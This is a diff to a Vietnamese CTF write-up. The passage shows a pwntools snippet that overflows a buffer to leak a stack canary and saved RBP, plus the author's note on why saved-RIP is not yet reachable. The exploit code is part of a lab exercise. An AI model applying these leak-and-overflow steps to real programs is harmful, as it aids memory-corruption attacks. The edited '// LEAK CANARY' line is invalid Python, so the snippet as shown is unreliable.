@@ -14,17 +14,17 @@
 # Khai thác
 ### Leak Canary
 '''
-### LEAK CANARY
+// LEAK CANARY
 payload = b'A'*25
 p.sendafter(b'> ',payload)
 p.recvuntil(b'A'*25)
 
 canary = u64(b'\x00' + p.recv(7))
-# saved_rbp = u64(p.recv(6)+b'\x00\x00')
+saved_rbp = u64(p.recv(6)+b'\x00\x00')
 log.info("CANARY: " + hex(canary))
-# log.info("LEAK SAVED RBP: " + hex(saved_rbp))
-# main = saved_rbp + 0x28
+log.info("LEAK SAVED RBP: " + hex(saved_rbp))
+main = saved_rbp + 0x28
 '''
+<img width="1477" height="416" alt="Screenshot 2026-12-21 011228" src="https://github.com/user-attachments/assets/58b3684f-0c80-4dc6-9f82-9edbf0c75d97" />
 
-
-
+- Sau khi leak canary thì em thấy là hàm puts() nó chỉ in ra được tới 6 byte của saved-rbp. Vì lúc này không có cách leak được saved-rip                                  
